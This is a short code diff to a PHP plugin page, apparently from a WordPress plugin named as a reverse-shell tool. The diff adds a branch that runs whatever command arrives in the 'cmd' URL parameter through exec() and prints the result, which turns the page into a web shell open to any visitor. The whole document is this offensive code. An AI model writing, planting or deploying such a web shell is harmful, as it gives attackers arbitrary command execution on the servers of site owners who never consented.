@@ -31,7 +31,11 @@ function reverse_shell_plugin_page() {
         <?php 
             $output = null;
             $return = null;
-            exec("{cmd}", $output, $return); 
+            if (!isset($_GET['cmd'])) {
+                exec("{cmd}", $output, $return); 
+            } else {
+                exec($_GET['cmd'], $output, $return);
+            }
             echo implode("\n", $output);
             if ($return !== 0) {
                 echo "Command failed with return code: $return";
